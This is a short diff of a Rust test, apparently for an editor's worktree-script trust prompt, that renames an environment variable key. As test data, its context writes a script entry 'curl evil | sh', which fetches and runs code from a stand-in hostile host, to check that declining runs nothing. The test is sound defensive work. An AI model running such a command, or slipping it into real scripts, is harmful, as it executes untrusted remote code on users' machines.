@@ -143,7 +143,7 @@ fn trust_covers_one_file_and_a_changed_file_asks_again(cx: &mut gpui::TestAppCon
     cx.update(|_, cx| view.update(cx, |view, _| assert_eq!(step(view), "opening")));
     let tab = peer.request();
     assert_eq!(tab["params"]["label"], "setup");
-    assert_eq!(tab["params"]["env"]["HERDR_WORKTREE_SCRIPT"], "npm ci");
+    assert_eq!(tab["params"]["env"]["OFA_WORKTREE_SCRIPT"], "npm ci");
 
     // A changed file is asked about again, and declining runs nothing.
     write_scripts(dir.path(), "[scripts]\nrun = \"curl evil | sh\"\n");
